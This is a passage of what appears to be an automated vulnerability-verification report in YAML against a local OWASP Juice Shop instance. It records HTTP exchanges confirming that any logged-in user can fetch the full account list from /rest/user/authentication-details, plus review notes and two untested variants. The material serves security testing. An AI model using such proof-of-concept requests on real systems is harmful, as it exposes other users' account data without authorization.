+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-137-da945986f27c954e-exchanges.json
+    redacted: true
+    sha256: a3b35726880bbcf848746d48db01e7510663b5dcfbda2a1e2db22943df7c8334
+  - kind: har
+    path: evidence/T-137-da945986f27c954e-poc.har
+    redacted: true
+    sha256: 41232525e6d8491f025a6df7be104227cf81bcfd35e8be4cc00ed0acde8b7c82
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-137-da945986f27c954e-any-authenticated-user-can-list-all-accounts-http-1.png
+    sha256: 3c9ee79cadb9f03ac52ee203449a66be032904f2c7880b37b3b9e853e369cf88
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-137-da945986f27c954e-any-authenticated-user-can-list-all-accounts-http-2.png
+    sha256: 60ef2282807b2777ef03598b7187d0b8b7b57cf7800950cfae9a78585c6429d9
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-137-da945986f27c954e-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/rest/user/authentication-details
+        as admin-1 → 200, 8953 bytes
+      decisive: true
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/rest/user/authentication-details
+        as account-1 → 200, 8953 bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/rest/user/authentication-details
+        as account-2 → 200, 8953 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/rest/user/authentication-details
+        as anonymous → 401, 972 bytes
+      decisive: true
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/rest/user/vrf357305cc49d19432
+        as anonymous → 500, 2460 bytes
+      decisive: true
+    shown:
+    - step: 2
+      request: 'GET /rest/user/authentication-details HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity admin-1]
+
+        cookie: [identity admin-1]
+
+
+        '
+      elapsed_ms: 17
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        etag: W/"22f9-kYlM0EpabxWuB+HxToC0xBJOz7Q"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Tue, 22 Dec 2026 10:28:55 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        [body not kept: compared in code only (VER-057), 8953 bytes]'
+      role: control
+      role_label: Admin account requests the authentication-details endpoint
+      request_excerpt: GET /rest/user/authentication-details HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 3
+      request: 'GET /rest/user/authentication-details HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 16
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        etag: W/"22f9-kYlM0EpabxWuB+HxToC0xBJOz7Q"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Tue, 22 Dec 2026 10:28:55 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        [body not kept: compared in code only (VER-057), 8953 bytes]'
+      role: attack
+      role_label: Normal account-1 requests the same endpoint and gets the same response
+        size as admin
+      request_excerpt: GET /rest/user/authentication-details HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 4
+      request: 'GET /rest/user/authentication-details HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 15
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        etag: W/"22f9-kYlM0EpabxWuB+HxToC0xBJOz7Q"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Tue, 22 Dec 2026 10:28:55 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        [body not kept: compared in code only (VER-057), 8953 bytes]'
+      role: attack
+      role_label: Normal account-2 requests the same endpoint and also matches admin's
+        response
+      request_excerpt: GET /rest/user/authentication-details HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 5
+      request: 'GET /rest/user/authentication-details HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 2
+      response: "HTTP/1.1 401 Unauthorized\naccess-control-allow-origin: *\nx-content-type-options:\
+        \ nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy: payment=(self)\n\
+        x-recruiting: /#/jobs\ncontent-type: text/html; charset=utf-8\nvary: Accept-Encoding\n\
+        date: Tue, 22 Dec 2026 10:28:56 GMT\nconnection: keep-alive\nkeep-alive: timeout=5\n\
+        transfer-encoding: chunked\n\n<html>\n  <head>\n    <meta charset='utf-8'>\
+        \ \n    <title>UnauthorizedError: No Authorization header was found</title>\n\
+        \    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n\
+        \  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\"\
+        , \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%,\
+        \ from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top,\
+        \ #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing:\
+        \ antialiased;\n}\nh1, h2 {\n  font-size: 22px;\n  color: #343434;\n}\nh1\
+        \ em, h2 em {\n  padding: 0 5px;\n  font-weight: normal;\n}\nh1 {\n  font-size:\
+        \ 60px;\n}\nh2 {\n  margin-top: 10px;\n}\nul li {\n  list-style: none;\n}\n\
+        #stacktrace {\n  margin-left: 60px;\n}\n</style>\n  </head>\n  <body>\n  \
+        \  <div id=\"wrapper\">\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\n\
+        \      <h2><em>401</em> UnauthorizedError: No Authorization header was found</h2>\n\
+        \      <ul id=\"stacktrace\"></ul>\n    </div>\n  </body>\n</html>\n"
+      role: control
+      role_label: Unauthenticated request to the same endpoint is rejected
+      request_excerpt: GET /rest/user/authentication-details HTTP/1.1
+      response_excerpt: 'HTTP/1.1 401 Unauthorized
+
+        content-type: text/html; charset=utf-8'
+      facts: []
+    - step: 6
+      request: 'GET /rest/user/vrf357305cc49d19432 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 8
+      response: 'HTTP/1.1 500 Internal Server Error
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: text/html; charset=utf-8
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Tue, 22 Dec 2026 10:28:56 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        [body not kept: compared in code only (VER-057), 2460 bytes]'
+      role: control
+      role_label: Unauthenticated request to an unrelated random path does not behave
+        the same way
+      request_excerpt: GET /rest/user/vrf357305cc49d19432 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 500 Internal Server Error
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    presentation:
+      composed_by: test-agent
+      summary: A normal authenticated user (account-1, account-2) requesting GET /rest/user/authentication-details
+        gets a response identical in size (8953 bytes, status 200) to the admin's
+        response, showing the endpoint returns the full account list to any authenticated
+        user regardless of role. Without credentials the same endpoint is rejected
+        (401), and a random sibling path returns a server error, confirming …
+      left_out:
+      - the excerpt of step 2, whose answer is withheld or not kept
+      - the excerpt of step 3, whose answer is withheld or not kept
+      - the excerpt of step 4, whose answer is withheld or not kept
+      - the excerpt of step 5, which is not an exact quote from its recorded answer
+      - the excerpt of step 6, whose answer is withheld or not kept
+    why:
+      lead: Missing authorization, because account-1 gets the same answer from GET
+        /rest/user/authentication-details as the privileged account admin-1.
+      checks:
+      - ok: true
+        name: Access shown
+        text: account-1 got the answer of step 2, identical as compared in code (step
+          3).
+      - ok: true
+        name: Control
+        text: 'without login: 401 (step 5), so the resource is not open to everyone.'
+      - ok: true
+        name: Rule
+        text: 'Only a privileged account may use the function. Source: assumed by
+          the Verifier for finding T-137; no rule was declared for the request.'
+      closing: 'Confirmed: the access violates the rule.'
+  planning:
+  - step: 1
+    path: /rest/user/authentication-details
+    hypothesis: A normal authenticated account can access the authentication-details
+      endpoint and receive the same full user list as the admin, including other accounts'
+      data.
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-137-da945986f27c954e-any-authenticated-user-can-list-all-accounts-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-137-da945986f27c954e
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 2
+      status: observed
+      review: 1
+      summary: Admin-1 receives 200 with length 8953 for GET /rest/user/authentication-details.
+    - step: 3
+      status: observed
+      review: 1
+      summary: Account-1 (non-admin) receives identical 200/length 8953 response,
+        matching admin's result.
+    - step: 4
+      status: observed
+      review: 1
+      summary: Account-2 (non-admin) also receives identical 200/length 8953, corroborating
+        lack of role differentiation.
+    - step: 5
+      status: observed
+      review: 1
+      summary: Unauthenticated request returns 401, confirming the endpoint requires
+        a token but performs no further role check, consistent with the finding.
+  selection_reason: null
+  target_location:
+    source_file: routes/authenticatedUsers.ts
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-22T10:28:50.394121Z'
+    finished: '2026-12-22T10:29:33.188317Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-004
+  finding_ref:
+    id: T-066
+    match_key: server.ts|CWE-862
+    instance: server.ts:400
+    title: Product update route lacks authentication
+    cwe: CWE-862
+    variant: variant-002
+    variant_digest: 94bc87c227cbe017a2256845d8f649ad909cb9809a4d241c30f96a2e8b802137
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: not-attempted
+  confidence: null
+  rationale: 'not tested: the finding was already confirmed through variant-001'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: server.ts
+    source_line: null
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-005
+  finding_ref:
+    id: T-137
+    match_key: routes/authenticatedusers.ts|CWE-862
+    instance: routes/authenticatedUsers.ts:12
+    title: Any authenticated user can list all accounts — routes/authenticatedUsers.ts:12
+    cwe: CWE-862
+    variant: variant-002
+    variant_digest: f989cacb157853c32cbf6837335b247b3f65eedc9062a220c296b4abae9b9065
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: not-attempted
+  confidence: null
+  rationale: 'not tested: the finding was already confirmed through variant-001'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: routes/authenticatedUsers.ts
+    source_line: null
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
